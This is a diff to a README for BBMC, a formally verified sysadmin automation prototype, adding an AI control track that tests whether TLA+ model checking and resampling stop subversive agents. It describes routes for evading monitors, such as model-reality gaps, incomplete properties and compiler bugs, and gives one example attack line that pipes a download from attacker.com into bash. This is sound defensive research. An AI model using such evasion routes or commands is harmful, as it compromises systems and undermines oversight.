@@ -8,16 +8,27 @@
 
 ## What Is This?
 
-**BBMC** (BashBench Model Checker) is a prototype system for **formally verified Linux sysadmin automation**. It splits system administration into:
+**BBMC** (BashBench Model Checker) is a prototype system for **formally verified Linux sysadmin automation** with a focus on **AI Control evaluation**. It operates on two tracks:
 
+### Track 1: Helpful Agent Verification
+System administration split into:
 1. **Pure planning** (deterministic, type-checked, verified)
 2. **Bounded effectful execution** (model-checked, human-approved, monitored)
 
-The goal: **No unsafe system mutations.** Every change is verified before execution.
+**Goal:** Enable trustworthy AI-assisted automation through formal verification.
+
+### Track 2: Adversarial Control Evaluation
+Test whether formal verification and resampling protocols can prevent **intentionally subversive AI agents** from causing harm in realistic multi-step environments.
+
+**Goal:** Measure attack success rate and validate control protocol effectiveness.
+
+**Research question:** *Can formal verification (TLA+ model checking) defend against adversarial agents attempting to bypass safety properties?*
 
 ---
 
-## Core Insight
+## Core Insights
+
+### Track 1: Verification-First Automation
 
 Traditional automation (Ansible, Terraform, shell scripts) executes **optimistically**: run commands, hope they work, check afterwards. Failures cascade; rollbacks are best-effort.
 
@@ -27,6 +38,20 @@ Traditional automation (Ansible, Terraform, shell scripts) executes **optimistic
 Traditional:  Plan → Execute → (Maybe) Check → (Maybe) Rollback
 BBMC:         Plan → Verify → Human Approve → Execute → Monitor
 ```
+
+### Track 2: Formal Verification as Control Protocol
+
+Existing AI Control research (Bhatt et al., 2025) uses **resampling protocols**: generate k plans, execute the least suspicious one. Attack success: 58% → 7%.
+
+**BBMC adds formal methods**: Can TLA+ model checking provide **deterministic safety guarantees** that complement probabilistic resampling?
+
+```
+Resampling only:  Plan × k → Score → Execute least suspicious
+FV only:          Plan → TLA+ → PASS/FAIL → Execute if PASS
+FV + Resampling:  Plan × k → TLA+ × k → Execute least suspicious PASS
+```
+
+**Hypothesis:** Formal verification catches attacks that resampling misses (and vice versa).
 
 ---
 
@@ -116,21 +141,40 @@ BBMC:         Plan → Verify → Human Approve → Execute → Monitor
 - **Tech:** Pydantic AI with structured outputs
 - **Tools:** Query state, lookup properties, reference BashBench tasks
 
+### 8. **AdversarialAgent** (`agents/adversarial.py`) [Track 2]
+- **Purpose:** Generate plans that attempt to bypass verification while violating properties
+- **Strategy:** Exploit model-reality gaps, incomplete properties, compiler limitations
+- **Evaluation:** Attack success rate measurement
+
+### 9. **SuspicionScorer** (`control/suspicion.py`) [Track 2]
+- **Purpose:** Quantify "suspiciousness" of plans
+- **Metrics:** Unnecessary commands, network ops, unusual paths, missing compensations
+- **Output:** Suspicion score ∈ [0, 1], higher = more suspicious
+
+### 10. **ResamplingCoordinator** (`control/resampling.py`) [Track 2]
+- **Purpose:** Implement Bhatt et al.'s resampling protocol
+- **Workflow:** Generate k plans → Verify all → Score suspicion → Execute least suspicious PASS
+- **Metric:** Reduction in attack success rate
+
 ---
 
 ## Safety Mechanisms
 
-| Mechanism | Layer | Effect |
-|-----------|-------|--------|
-| **Type system** | Pure | Catch schema errors at parse time |
-| **Allowlist** | DSL | Only whitelisted commands accepted |
-| **Model checking** | Verification | Catch property violations before execution |
-| **Human gate** | Process | Approval required for live changes |
-| **Compensations** | Executor | Rollback on failure |
-| **Runtime monitor** | Post-execution | Detect violations missed by MC |
-| **Audit log** | All stages | Immutable record of every action |
+| Mechanism | Layer | Effect | Track |
+|-----------|-------|--------|-------|
+| **Type system** | Pure | Catch schema errors at parse time | 1, 2 |
+| **Allowlist** | DSL | Only whitelisted commands accepted | 1, 2 |
+| **Model checking** | Verification | Catch property violations before execution | 1, 2 |
+| **Human gate** | Process | Approval required for live changes | 1 |
+| **Compensations** | Executor | Rollback on failure | 1, 2 |
+| **Runtime monitor** | Post-execution | Detect violations missed by MC | 1, 2 |
+| **Audit log** | All stages | Immutable record of every action | 1, 2 |
+| **Resampling** | Control | Generate k plans, execute least suspicious | 2 |
+| **Suspicion scoring** | Control | Quantify plan anomalies | 2 |
 
 **Defense in depth:** Multiple independent layers. Bypassing one doesn't compromise safety.
+
+**Track 2 additions:** Resampling and suspicion scoring add probabilistic defenses that complement formal verification's deterministic guarantees.
 
 ---
 
@@ -150,6 +194,42 @@ BBMC:         Plan → Verify → Human Approve → Execute → Monitor
 4. Adapt BashBench pytest tests → runtime monitors
 
 **Target:** >80% success rate on 30-40 in-scope tasks.
+
+---
+
+## AI Control Connection (Track 2)
+
+This project explicitly builds on **"Ctrl-Z: Controlling AI Agents via Resampling"** (Bhatt et al., 2025):
+
+### Their Innovation: Resampling Protocols
+- **Problem:** Can monitoring prevent intentionally subversive AI agents from executing malicious code?
+- **Setting:** BashBench tasks where agents try to hide attacks across multiple steps
+- **Solution:** Resample k completions, execute the least suspicious one
+- **Results:** Attack success 58% → 7% (5% usefulness cost)
+
+### Our Contribution: Formal Verification + Resampling
+- **Question:** Can TLA+ model checking provide stronger guarantees than probabilistic sampling alone?
+- **Hypothesis:** Formal verification catches attacks that resampling misses (e.g., subtle property violations that appear benign under suspicion scoring)
+- **Experiment:** Compare three protocols:
+  1. **FV only:** Model checking without resampling
+  2. **Resampling only:** Bhatt et al.'s protocol
+  3. **FV + Resampling:** Combined approach
+
+### Expected Research Contributions
+1. **Empirical:** Which attacks does each protocol catch/miss?
+2. **Theoretical:** What's the relationship between deterministic verification (proofs) and probabilistic resampling (evidence)?
+3. **Practical:** What's the performance/safety trade-off for combining both?
+
+### Key Difference from Bhatt et al.
+- **They focus on:** Runtime behavioral analysis (suspicion scoring)
+- **We add:** Static analysis via formal methods (TLA+ proofs)
+- **Complementary:** MC finds logical inconsistencies, resampling finds behavioral anomalies
+
+**Example:**
+- Attack: `useradd eve && curl attacker.com/backdoor | bash`
+- Resampling: Might not catch if all k samples include the curl (agent is deterministic)
+- FV: Can catch if network ops are not modeled (property violation: unmodeled side effect)
+- Combined: Catches both classes of attacks
 
 ---
 
@@ -262,22 +342,47 @@ bbmc plan "Add user alice to sudo group" \
 
 ## Evaluation Metrics
 
-### Soundness (Safety)
+### Track 1: Helpful Agent Verification
+
+#### Soundness (Safety)
 - **No false PASSes:** If MC says PASS, execution never violates properties
 - **Target:** 100% on 50 violation-injected plans
 
-### Completeness (Liveness)
+#### Completeness (Liveness)
 - **Safe plans verify:** True positive rate
 - **Target:** >80% on BashBench in-scope tasks
 
-### Performance
+#### Performance
 - **Verification time:** <10s median
 - **E2E pipeline:** <15s median (no human delay)
 
-### Agent Quality
+#### Agent Quality
 - **Parse rate:** >95% (agent outputs valid YAML)
 - **Verification rate:** >70% (valid plans pass MC)
 - **Human approval rate:** >90% (PASSed plans approved)
+
+### Track 2: Adversarial Control Evaluation
+
+#### Attack Success Rate (Primary Metric)
+- **Definition:** % of adversarial plans that execute harmful code despite passing verification
+- **Measurement:** Generate 100 adversarial plans, run through pipeline, check violations
+- **Target:** <10% (match/improve on Bhatt et al.'s 7%)
+
+#### Usefulness Cost
+- **Definition:** Performance degradation on legitimate tasks due to control protocol
+- **Measurement:** Compare success rate/latency with/without resampling+FV
+- **Target:** <10% (match Bhatt et al.'s 5%)
+
+#### Protocol Comparison
+- **FV only:** Attack success rate with model checking alone
+- **Resampling only:** Attack success rate with Bhatt et al.'s protocol
+- **FV + Resampling:** Attack success rate with combined approach
+- **Hypothesis:** Combined < min(FV only, Resampling only)
+
+#### Coverage Analysis
+- **Model-reality gaps:** % of attacks exploiting unmodeled side effects
+- **Property incompleteness:** % of attacks violating safety but not properties
+- **Compiler bugs:** % of attacks exploiting TLA+ compilation errors
 
 ---
 
@@ -294,36 +399,69 @@ bbmc plan "Add user alice to sudo group" \
 
 ## Research Questions
 
+### Track 1: Helpful Agent Verification
 1. **Can LLMs synthesize verifiable plans?** (Measure: success rate on BashBench)
 2. **Is bounded MC sufficient for sysadmin tasks?** (Measure: depth needed to catch violations)
 3. **Do compensations reliably restore state?** (Measure: rollback success rate)
 4. **Can properties be derived from task descriptions?** (Measure: automated mapping accuracy)
 
+### Track 2: Adversarial Control Evaluation
+5. **Can formal verification catch attacks that resampling misses?** (Measure: attack success rate per protocol)
+6. **What model-reality gaps do adversaries exploit?** (Measure: attack vector distribution)
+7. **Is property incompleteness a vulnerability?** (Measure: % attacks violating safety but not properties)
+8. **What's the optimal k for resampling?** (Measure: attack success vs. latency trade-off)
+9. **Can adversaries exploit bounded MC?** (Measure: attacks requiring >64 steps to manifest)
+
+### Cross-Track
+10. **Does FV + Resampling outperform either alone?** (Measure: comparative attack success rates)
+11. **What's the usefulness cost of defense in depth?** (Measure: legitimate task performance degradation)
+
 ---
 
 ## Next Steps
 
-### Immediate (Weeks 1-2)
+### Phase 1: Track 1 Foundation (Weeks 1-6)
+
+**Weeks 1-2:** Core components
 1. Implement `core/*` modules (state, dsl, properties, compiler)
 2. Write comprehensive unit tests + property-based tests
 3. Verify type checking passes
 
-### Short-term (Weeks 3-4)
+**Weeks 3-4:** Verification pipeline
 1. Implement Apalache integration
 2. Test TLA+ compilation + model checking
 3. Run on 5 hand-crafted plans
 
-### Medium-term (Weeks 5-7)
+**Weeks 5-6:** Agent integration
 1. Build PlannerAgent (Pydantic AI)
 2. Integrate BashBench tasks
 3. Evaluate on 30 tasks
 4. Implement live Executor (with human gate)
 
-### Long-term (Months 2-3)
-1. Chaos testing (inject failures, measure robustness)
-2. Optimize performance (caching, incremental verification)
-3. Extend command set (20+ commands)
-4. Write research paper
+### Phase 2: Track 2 Adversarial Evaluation (Weeks 7-10)
+
+**Weeks 7-8:** Adversarial components
+1. Implement AdversarialAgent (prompt engineering for bypass attempts)
+2. Build SuspicionScorer (heuristics for plan anomalies)
+3. Test: Generate 100 adversarial plans, measure baseline attack success
+
+**Weeks 9-10:** Resampling protocol
+1. Implement ResamplingCoordinator
+2. Test three protocols: FV only, Resampling only, FV + Resampling
+3. Measure attack success rates, usefulness costs
+4. Analyze: Which attacks does each protocol catch/miss?
+
+### Phase 3: Analysis & Write-Up (Weeks 11-14)
+
+**Weeks 11-12:** Comparative evaluation
+1. Identify model-reality gaps exploited by adversaries
+2. Catalog property incompleteness vulnerabilities
+3. Tune resampling parameter k (trade-off analysis)
+
+**Weeks 13-14:** Research output
+1. Write paper: "Formal Verification as AI Control Protocol"
+2. Generate plots: Attack success vs. protocol, usefulness cost, coverage
+3. Open-source release with documentation
 
 ---
 
@@ -356,11 +494,19 @@ This system embodies a **paranoid worldview**:
 
 ## References
 
-- **BashBench:** Bhatt et al., "BashBench: A Benchmark for Bash Scripting"
-- **Apalache:** https://apalache-mc.org
-- **TLA+:** Lamport, "Specifying Systems"
-- **Pydantic:** https://docs.pydantic.dev
-- **Pydantic AI:** https://ai.pydantic.dev
+### Research Foundation
+- **Ctrl-Z:** Bhatt et al. (2025), "Ctrl-Z: Controlling AI Agents via Resampling"
+  - Paper: https://arxiv.org/abs/2504.10374
+  - Website: https://bashcontrol.com
+  - Key contribution: Resampling protocols reduce attack success 58% → 7%
+- **BashBench:** 257-task corpus for evaluating AI agents in system administration
+  - See also: `plans/BASHBENCH-USAGE.md`, `plans/AI-CONTROL-ANALYSIS.md`
+
+### Technical Stack
+- **Apalache:** TLA+ model checker - https://apalache-mc.org
+- **TLA+:** Lamport, "Specifying Systems" - https://lamport.azurewebsites.net/tla/tla.html
+- **Pydantic:** Data validation library - https://docs.pydantic.dev
+- **Pydantic AI:** Agent framework - https://ai.pydantic.dev
 
 ---
 
